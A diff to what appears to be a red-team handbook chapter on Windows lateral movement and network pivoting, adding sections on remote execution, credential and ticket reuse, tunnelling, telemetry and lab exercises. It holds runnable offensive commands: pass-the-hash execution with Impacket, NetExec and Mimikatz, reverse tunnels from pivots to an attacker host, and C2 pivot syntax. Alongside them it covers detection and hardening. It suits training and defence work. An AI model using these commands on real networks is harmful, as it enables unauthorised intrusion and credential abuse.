@@ -108,24 +108,34 @@ proxychains4 nmap -sT -Pn -p 445,3389,5985 <INTERNAL_IP>
 Unlike SOCKS proxies, **Ligolo-ng** creates a virtual kernel TUN interface (`ligolo`), allowing `nmap`, `nxc`, `bloodhound`, and `evil-winrm` to run **natively** against internal CIDRs with zero `proxychains` overhead.
 
 ```bash
-# Attacker: create TUN device & start TLS proxy server
-sudo ip tuntap add user $USER mode tun ligolo
-sudo ip link set ligolo up
+# Attacker (Ligolo-ng >= 0.6): create TUN interface in-console & start TLS proxy server
 ./proxy -selfcert
+# Optionally auto-create interface:
+# ligolo-ng » interface_create --name "evil-cha"
+# Or manually on Linux:
+sudo ip tuntap add user "$USER" mode tun ligolo
+sudo ip link set ligolo up
 
-# Pivot target (Linux/Windows): connect agent back to attacker
+# Pivot target (Linux/Windows): connect agent back to attacker (no admin required on agent)
 ./agent -connect <ATTACKER_IP>:11601 -ignore-cert
+# For TLS fingerprint pinning instead of -ignore-cert:
+# ./agent -connect <ATTACKER_IP>:11601 -accept-fingerprint <FINGERPRINT>
 
 # Inside Ligolo proxy console:
 ligolo-ng » session          # Select connected agent
 ligolo-ng » ifconfig         # Inspect pivot's internal interfaces & subnets
-ligolo-ng » start            # Start tunnel
+[Agent : user@host] » tunnel_start --tun evil-cha   # Start tunnel on chosen interface
 
-# Attacker (new terminal): route internal CIDR through ligolo TUN
-sudo ip route add 172.16.5.0/24 dev ligolo
+# Add route either manually or via Ligolo >= 0.6 helper command:
+ligolo-ng » interface_add_route --name evil-cha --route 192.168.2.0/24
+# Manual Linux equivalent:
+sudo ip route add 192.168.2.0/24 dev evil-cha
 
 # Reverse listener inside Ligolo (catch reverse shells from internal subnet!)
-ligolo-ng » listener_add --addr 0.0.0.0:4444 --to 127.0.0.1:4444 --tcp
+[Agent : user@host] » listener_add --addr 0.0.0.0:4444 --to 127.0.0.1:4444 --tcp
+# View/stop listeners:
+[Agent : user@host] » listener_list
+[Agent : user@host] » listener_stop 0
 ```
 
 ---
@@ -194,7 +204,259 @@ Lateral movement creates authentication and network telemetry: Windows `4624` lo
 
 ---
 
-## 7. Detection, Hardening & References
+## 7. Windows Remote Execution Deep Dive
+
+Lateral movement execution methods differ mainly in **authenticated protocol, service created, output channel, firewall requirements, and telemetry**.
+
+| Method | Protocol / Ports | Command Examples | Typical Artifacts |
+|---|---|---|---|
+| **PsExec** | SMB/RPC 445/135 | `impacket-psexec domain/user:pass@target`, `psexec.exe \\target -s cmd` | Service `PSEXESVC`, binary dropped to `ADMIN$`, Event 7045, 4624 type 3, 5140/5145, named pipe |
+| **SMBExec** | SMB/RPC | `impacket-smbexec domain/user:pass@target` | Creates service with `cmd.exe /Q /c ...` redirecting output to temp file; no large binary drop; service events |
+| **WMIExec** | WMI/RPC 135 + dynamic RPC, SMB output | `impacket-wmiexec domain/user:pass@target`, `wmic /node:target process call create` | WMI process creation, output file under `ADMIN$` read via SMB, `Win32_Process` events |
+| **AtExec** | Task Scheduler / RPC | `impacket-atexec domain/user:pass@target "whoami"` | Scheduled task creation (`4698`), task service events, output file |
+| **DCOMExec** | DCOM/RPC | `impacket-dcomexec domain/user:pass@target` (`-object MMC20`/`ShellWindows`/`ShellBrowserWindow`) | DCOM activation, service/process events, dynamic RPC |
+| **WinRM / PowerShell Remoting** | 5985 HTTP / 5986 HTTPS | `evil-winrm -i target -u user -H hash`, `nxc winrm ... -X 'whoami'`, `Invoke-Command` | PowerShell 4103/4104, WinRM operational logs, 4624 type 3, process events |
+| **Scheduled Task** | SMB/RPC/AT | `schtasks /S target /U ... /P ... /Create ...`, `impacket-atexec` | 4698/4699 task creation/deletion, `schtasks` process, task XML |
+| **SCM Service** | SMB/RPC | `sc \\target create ...`, `sc \\target start ...` | 7045 service creation, 4697, service binary/command line |
+| **RDP** | 3389 | `xfreerdp3 /v:target /u:user /p:pass /d:domain`, `mstsc` | 4624 type 10, RDP client logs, `TerminalServices` operational logs |
+| **WMI/CIM** | 135/RPC | `Invoke-CimMethod -ClassName Win32_Process -MethodName Create ...` | WMI-Activity logs, process creation, dynamic RPC |
+| **WinRS** | WinRM | `winrs -r:target -u:domain\user -p:pass "cmd /c whoami"` | WinRM and process telemetry |
+
+### Impacket & NetExec Execution Examples
+
+```bash
+# Pass-the-hash / password execution
+impacket-psexec -hashes :<NT_HASH> <DOMAIN>/<USER>@<TARGET_IP>
+impacket-smbexec -hashes :<NT_HASH> <DOMAIN>/<USER>@<TARGET_IP>
+impacket-wmiexec -hashes :<NT_HASH> <DOMAIN>/<USER>@<TARGET_IP> "whoami"
+impacket-dcomexec -hashes :<NT_HASH> <DOMAIN>/<USER>@<TARGET_IP>
+impacket-atexec -hashes :<NT_HASH> <DOMAIN>/<USER>@<TARGET_IP> "cmd /c whoami > C:\\Temp\\out.txt"
+
+# Kerberos ticket authentication (-k -no-pass with KRB5CCNAME set and FQDN target)
+export KRB5CCNAME=/path/ticket.ccache
+impacket-wmiexec -k -no-pass <DOMAIN>/<USER>@<TARGET_FQDN>
+
+# NetExec remote command execution
+nxc smb <TARGET_IP> -u '<USER>' -p '<PASS>' -x "whoami"
+nxc smb <TARGET_IP> -u '<USER>' -H '<NT_HASH>' -X "Get-Process | Select -First 3"
+nxc winrm <TARGET_IP> -u '<USER>' -p '<PASS>' -X "whoami /all"
+nxc smb <TARGET_IP> -u '<USER>' -p '<PASS>' --exec-method wmiexec -x "hostname"
+```
+
+### Native Windows Remote Management
+
+```powershell
+# PowerShell Remoting (domain or credential-based)
+$cred = Get-Credential
+Invoke-Command -ComputerName <TARGET> -Credential $cred -ScriptBlock { whoami; hostname }
+Enter-PSSession -ComputerName <TARGET> -Credential $cred
+New-PSSession -ComputerName <TARGET> -Credential $cred
+
+# CIM/WMI process creation
+$cs = New-CimSession -ComputerName <TARGET> -Credential $cred
+Invoke-CimMethod -CimSession $cs -ClassName Win32_Process -MethodName Create -Arguments @{CommandLine='cmd /c whoami > C:\Temp\out.txt'}
+
+# DCOM example (MMC20.Application) — requires DCOM/RPC reachability and admin
+$com = [activator]::CreateInstance([type]::GetTypeFromProgID("MMC20.Application", "<TARGET>"))
+$com.Document.ActiveView.ExecuteShellCommand("cmd.exe", $null, "/c whoami > C:\Temp\out.txt", "7")
+```
+
+```cmd
+:: Remote service/task management with explicit credentials
+sc \\<TARGET> create SvcName binPath= "cmd /c whoami > C:\Temp\out.txt" start= demand
+sc \\<TARGET> start SvcName
+sc \\<TARGET> delete SvcName
+
+schtasks /S <TARGET> /U <DOMAIN>\<USER> /P <PASS> /CREATE /TN "TaskName" /TR "cmd /c whoami" /SC ONCE /ST 23:59 /RU SYSTEM /F
+schtasks /S <TARGET> /U <DOMAIN>\<USER> /P <PASS> /RUN /TN "TaskName"
+schtasks /S <TARGET> /U <DOMAIN>\<USER> /P <PASS> /DELETE /TN "TaskName" /F
+
+:: SMB admin shares
+net use \\<TARGET>\C$ /user:<DOMAIN>\<USER> <PASS>
+dir \\<TARGET>\C$
+copy tool.exe \\<TARGET>\C$\Windows\Temp\tool.exe
+```
+
+### RDP & Restricted Admin
+
+```bash
+# Basic RDP from Linux (use a clean profile/directory per engagement)
+xfreerdp3 /v:<TARGET_IP> /u:<USER> /p:<PASS> /d:<DOMAIN> /dynamic-resolution /cert:ignore +clipboard
+# Pass-the-hash requires Restricted Admin mode on target (DisableRestrictedAdmin=0):
+xfreerdp3 /v:<TARGET_IP> /u:Administrator /pth:<NT_HASH> /d:<DOMAIN> /cert:ignore
+```
+
+Restricted Admin (`/restricted-admin`) prevents forwarding credentials to the target, reducing credential exposure, but is disabled by default on modern Windows and should be controlled. Remote Credential Guard protects credentials during RDP from supported clients; do not confuse it with Restricted Admin. Always terminate sessions and disconnect cleanly; RDP artifacts include user profiles, recent documents, clipboard/Drive redirection, and logon events.
+
+---
+
+## 8. Credential & Ticket Movement in Practice
+
+### Overpass-the-Hash / Pass-the-Key
+
+With an NTLM hash or AES key, request a Kerberos TGT as if using a password/key, then use Kerberos service tickets. This is useful when NTLM is disabled or SMB signing makes NTLM less useful, and avoids sending NTLM while still requiring valid Kerberos credentials.
+
+```bash
+# Linux: get TGT with NT hash (RC4) or AES key
+impacket-getTGT -hashes :<NT_HASH> <DOMAIN>/<USER>
+impacket-getTGT -aesKey <AES256_KEY> <DOMAIN>/<USER>
+export KRB5CCNAME=$(pwd)/<USER>.ccache
+klist
+impacket-wmiexec -k -no-pass <DOMAIN>/<USER>@<TARGET_FQDN>
+```
+
+```cmd
+:: Windows (authorized lab): Rubeus
+Rubeus.exe asktgt /user:<USER> /domain:<DOMAIN> /rc4:<NT_HASH> /ptt
+Rubeus.exe asktgt /user:<USER> /domain:<DOMAIN> /aes256:<AES_KEY> /ptt
+:: Mimikatz alternative
+mimikatz.exe "sekurlsa::pth /user:<USER> /domain:<DOMAIN> /ntlm:<NT_HASH> /run:cmd.exe" exit
+```
+
+**Ticket cache/session caveats:** Kerberos uses SPNs based on the target hostname/FQDN. Using an IP triggers NTLM fallback or failure; ensure DNS resolves to the target and system time is within Kerberos skew (usually 5 minutes). `KRB5CCNAME` must point to the `.ccache`; Windows tickets are injected into a logon session (`/ptt`). Ticket encryption (`rc4_hmac` vs `aes256_cts_hmac_sha1`) and `msDS-SupportedEncryptionTypes` affect whether a requested ticket type succeeds.
+
+### Token Impersonation & Explicit Credentials
+
+- On Windows post-exploitation, `whoami /priv`, `getuid`, `impersonate`, `steal_token`, `rev2self`, `make_token` (Meterpreter/C2) or `Invoke-TokenManipulation` (PowerView? in some builds) allow using another logged-on user's token. Requires appropriate privileges (`SeDebugPrivilege`/admin) and a token available in an accessible session. Token theft often leaves no password but fails for network authentication unless delegation/credential material is available.
+- `runas /netonly /user:DOMAIN\user cmd` creates a network-only logon in the new process for remote SMB/WMI/RPC access; interactive logon requires the password.
+- `cmdkey /add:target /user:... /pass:...` stores credentials for `runas /savecred`; check `cmdkey /list`.
+- **PtT via Rubeus/Mimikatz** and **Pass-the-Certificate** (PKINIT) are covered in Chapter 07/10; certificates can be converted to TGT and NT hash (`certipy auth`).
+
+### Credential Material for Lateral Movement
+
+| Material | Can Authenticate Directly? | Notes |
+|---|---|---|
+| Plaintext password | Yes (NTLM/Kerberos) | Strongest; respect MFA/policy and lockout |
+| NT hash | Yes, NTLM only (unless overpass-the-hash to TGT) | Blocked by NTLM policy/Protected Users in many cases; SMB signing stops relay but not PtH |
+| AES128/256 key | Yes, Kerberos (`asktgt`/`aesKey`) | Needed for AES-only accounts/`msDS-SupportedEncryptionTypes` |
+| Kerberos TGT (.kirbi/.ccache) | Yes, request service tickets | Valid until expiry/renewal; injection into session/cache |
+| Kerberos TGS | Only to its target SPN/service | Not generic admin; may be used for service abuse / delegation |
+| AD CS certificate (.pfx) | Yes, PKINIT → TGT + NT hash (depending on config) | Certificate must have client-auth EKU/valid SAN and CA trust |
+| Net-NTLMv2 hash | No (unless relayed/cracked) | Offline cracking only, or SMB/LDAP/etc. relay |
+| DCC2 cache | No direct network auth | Cached domain logon only; crack offline |
+
+---
+
+## 9. Tunneling & Forwarding Deep Dive
+
+### SSH Patterns
+
+```bash
+# Local forward: local port 8080 -> target-internal host 10.0.0.5:80 via pivot
+ssh -N -L 127.0.0.1:8080:10.0.0.5:80 user@pivot
+# Remote forward: pivot listens 8080 -> attacker 127.0.0.1:80 (use GatewayPorts cautiously)
+ssh -N -R 127.0.0.1:8080:127.0.0.1:80 user@pivot
+# Dynamic SOCKS5 from attacker local port
+ssh -N -D 127.0.0.1:1080 user@pivot
+# Jump through a bastion to an internal host
+ssh -J user@jump1,user@jump2 user@internal
+# SSH config equivalent
+cat >> ~/.ssh/config <<'EOF'
+Host pivot
+  HostName 10.10.10.20
+  User user
+  LocalForward 1080 127.0.0.1:1080
+  # ProxyJump jump.example
+EOF
+ssh -N -f pivot
+```
+
+### `sshuttle`, `socat`, `proxychains` & `iptables`
+
+```bash
+# sshuttle: transparent TCP/DNS proxy over SSH (requires root on Linux client for transparent proxy)
+sshuttle -r user@pivot 10.0.0.0/8 --dns
+sshuttle --dns -r user@pivot 172.16.5.0/24
+
+# socat: relay local port to internal service through a pivot where you can execute socat
+socat TCP-LISTEN:8080,reuseaddr,fork TCP:127.0.0.1:80
+# Reverse relay from pivot to attacker: pivot exposes local 9000 to attacker's 9000
+socat TCP-LISTEN:9000,reuseaddr,fork TCP:<ATTACKER_IP>:9000
+# (Or run socat on pivot to connect to internal service and listen on pivot port; combine with SSH -L)
+
+# proxychains4 config example (~/.proxychains/proxychains.conf)
+cat > ~/.proxychains/proxychains.conf <<'EOF'
+dynamic_chain
+proxy_dns
+tcp_read_time_out 15000
+tcp_connect_time_out 8000
+[ProxyList]
+socks5 127.0.0.1 1080
+EOF
+proxychains4 -f ~/.proxychains/proxychains.conf nmap -sT -Pn -n -p445,3389,5985 <INTERNAL_IP>
+proxychains4 curl -s http://<INTERNAL_IP>/
+```
+
+SOCKS5 carries TCP; UDP/ICMP generally require a TUN-based tunnel (`ligolo-ng`, VPN, WireGuard) or a SOCKS-aware proxy with UDP support. `proxychains4` works best with dynamically linked TCP clients; DNS may leak unless `proxy_dns` is configured and trusted. For `nmap`, always use `-sT -Pn -n` (Connect scan, no ping) through TCP proxies; SYN scans and OS detection often fail.
+
+```bash
+# Enable IP forwarding/NAT on a Linux attacker acting as router (authorized lab)
+sudo sysctl -w net.ipv4.ip_forward=1
+sudo iptables -t nat -A POSTROUTING -o eth0 -j MASQUERADE
+sudo iptables -A FORWARD -i tun0 -o eth0 -j ACCEPT
+sudo iptables -A FORWARD -i eth0 -o tun0 -m state --state RELATED,ESTABLISHED -j ACCEPT
+```
+
+### Chisel, Ligolo, Gost and Cloud Tunnels
+
+```bash
+# Chisel reverse server + client SOCKS and port forward (v1.x syntax)
+./chisel server --reverse --port 8000 --tls-cert /path/cert.pem --tls-key /path/key.pem
+./chisel client --tls-skip-verify https://<ATTACKER_IP>:8000 R:socks
+./chisel client https://<ATTACKER_IP>:8000 R:1080:socks
+./chisel client https://<ATTACKER_IP>:8000 R:8080:10.10.10.5:80
+# (Default R:socks binds 127.0.0.1:1080 SOCKS5 on the server side; test exact version syntax.)
+
+# Ligolo-ng modern workflow (v0.6+): see section 4; interface_create/interface_add_route/tunnel_start
+# Gost (multi-protocol tunnel/proxy) example: local SOCKS5 forwarding through upstream
+gost -L socks5://:1080 -F relay://pivot:8080
+
+# DNS/ICMP tunnels (low bandwidth; authorized labs only)
+# dnscat2 server: ruby dnscat2-server.rb example.tld
+# dnscat2 client: ./dnscat2 example.tld
+# iodine (DNS tunnel): iodined -f 10.0.0.1 tunnel.example.tld ; iodine -f tunnel.example.tld
+```
+
+**C2 pivot integration:** Cobalt Strike beacons use `socks 1080` / `socks 1080 socks5 enable` (varies by version) and `portfwd add -L 8080 -P 8080 -r 10.0.0.5:80`; Sliver uses `socks5 add` and `portfwd add --remote 10.10.10.10:22`; Metasploit uses `route add <cidr> <session_id>`, `autoroute`, `portfwd add -l 8080 -p 80 -r <internal>`, and `use auxiliary/server/socks_proxy` with `set VERSION 5; set SRVPORT 1080; run -j`. Verify exact syntax for your framework version and refer to Chapter 14.
+
+### Double Pivoting & Routing Traps
+
+- **Preferred:** Ligolo-ng chaining (listener on Pivot A forwards to attacker proxy; deploy a second agent from Pivot B to that listener; add route for B's internal subnet via the new tunnel/interface). Keep one interface/route map per subnet; remove stale routes.
+- **SSH chaining:** `ssh -J pivotA pivotB`, nested `-L`/`-R`, or `ProxyCommand nc -X 5 -x 127.0.0.1:1080 %h %p` (via SOCKS). Avoid creating loops where both sides forward the same subnet.
+- **Routing:** check `ip route get <target>`, `traceroute`/`tracepath`, and firewall `FORWARD` chains. In containers/VPNs, default routes may conflict with corporate VPN or tunnel software; use specific CIDR routes, not default route replacement.
+- **DNS:** if internal DNS is only available inside, configure resolver reachable via tunnel or use `--dns` in sshuttle / `/etc/hosts` for known targets; otherwise Kerberos SPN resolution and virtual host discovery fail.
+- **Cleanup:** remove `ip route`, `iptables` rules, TUN interfaces, SSH forwards, portproxy entries, agents/listeners, and any downloaded tools. Document every change.
+
+---
+
+## 10. Lateral Movement OPSEC, Telemetry & Hardening
+
+| Technique | High-Value Telemetry | Noise / OPSEC Notes |
+|---|---|---|
+| PsExec | 7045 service creation, service binary path, 4624 type 3, 5140/5145 SMB access, named pipe `PSEXESVC`, Event 4688 process creation | Very noisy, binary drop; rename/custom service name helps only superficially and may break EDR signatures |
+| WMIExec / WMI | WMI-Activity operational logs (5857/5858/5860/5861), `Win32_Process` creation (4688/Sysmon 1), 4624 type 3, output file under ADMIN$ | Less service noise, still visible via WMI logs and SMB reads |
+| AtExec / Scheduled Tasks | 4698/4699/4702, Task Scheduler operational logs, `schtasks.exe`, task XML, 4688 | Task name/path artifacts; executed as configured user |
+| WinRM | 4624 type 3, WinRM operational logs (6/91/etc.), PowerShell 4103/4104, script block logging, AMSI | Encrypted HTTP/HTTPS but endpoint logging often detailed |
+| DCOM | DCOM/RPC firewall logs, process creation, 4624 type 3, service activation | Dynamic RPC ports can be blocked by firewall/segmentation |
+| RDP | 4624 type 10, 4778/4779 session events, TerminalServices logs, client IP | Interactive GUI may trigger user notices; clipboard/file redirection artifacts |
+| PtH/PtT | 4624 type 3 with NTLM/Kerberos, 4768/4769, 4672, 4648, unusual account/workstation pairs | Stolen credentials look legitimate; baseline admin behavior and restrict cross-tier logons |
+| Tunnels | Long-lived/periodic connections, unusual SNI/TLS fingerprints, high-entropy DNS, WebSocket upgrades, new portproxy routes, TUN/agent process names | Encrypts payload but metadata remains; egress proxy and NetFlow detection help |
+
+**Hardening priorities:** LAPS, Tier-0/1/2 admin separation, PAWs for admin, enforce SMB/LDAP signing, disable NTLM where feasible, Protected Users for Tier-0, host firewalls blocking workstation-to-workstation admin ports, restrict WinRM/RDP to jump hosts, egress allow-listing/DNS inspection, monitor service/task creation and portproxy/TUN changes, and remove local admin rights for helpdesk/operators unless required.
+
+---
+
+## 11. Lateral Movement Lab Exercises
+
+1. In a 2–3 VM lab (attacker, pivot, internal target), establish PtH execution via `wmiexec` and `nxc`; compare WMI and service telemetry.
+2. Convert a lab Kerberos TGT/TGS between `.kirbi` and `.ccache`; authenticate with `impacket-wmiexec -k` using FQDN, then demonstrate failure with IP.
+3. Configure Ligolo-ng v0.8 with `interface_create`/`tunnel_start`/`interface_add_route`; route to an internal subnet and remove routes/interfaces cleanly.
+4. Build an SSH `-D` SOCKS tunnel and an `sshuttle` route; scan internal services with `proxychains4 nmap -sT -Pn`.
+5. Set up Chisel reverse SOCKS + port forward; write a cleanup checklist and verify no listener remains.
+
+---
+
+## 12. Detection, Hardening & References
 
 - **Event ID `4624` (`Logon Type 3` / `9`) & `4672`:** Monitor cross-workstation admin logons and abnormal `NtLmSsp` activity.
 - **PortProxy Registry Key:** Alert on modifications to `HKLM\SYSTEM\CurrentControlSet\Services\PortProxy\v4tov4`.
@@ -204,3 +466,12 @@ Lateral movement creates authentication and network telemetry: Windows `4624` lo
 - Microsoft Learn — [Remote Credential Guard (and Restricted Admin mode comparison)](https://learn.microsoft.com/en-us/windows/security/identity-protection/remote-credential-guard)
 - Microsoft Learn — [Protected Users Security Group](https://learn.microsoft.com/en-us/windows-server/security/credentials-protection-and-management/protected-users-security-group)
 - MITRE ATT&CK — [T1550: Use Alternate Authentication Material](https://attack.mitre.org/techniques/T1550/) & [T1572: Protocol Tunneling](https://attack.mitre.org/techniques/T1572/)
+- Impacket — [Official Repository](https://github.com/fortra/impacket)
+- NetExec — [NetExec Wiki](https://www.netexec.wiki/)
+- `evil-winrm` — [Official Repository](https://github.com/Hackplayers/evil-winrm)
+- Chisel — [jpillora/chisel](https://github.com/jpillora/chisel)
+- `sshuttle` — [sshuttle/sshuttle](https://github.com/sshuttle/sshuttle)
+- Proxychains-ng — [rofl0r/proxychains-ng](https://github.com/rofl0r/proxychains-ng)
+- Sliver — [Official Documentation](https://sliver.sh/docs)
+- Microsoft Learn — [PsExec (Sysinternals)](https://learn.microsoft.com/en-us/sysinternals/downloads/psexec)
+- MITRE ATT&CK — [T1021: Remote Services](https://attack.mitre.org/techniques/T1021/), [T1021.002: SMB/Windows Admin Shares](https://attack.mitre.org/techniques/T1021/002/), [T1021.006: WinRM](https://attack.mitre.org/techniques/T1021/006/)
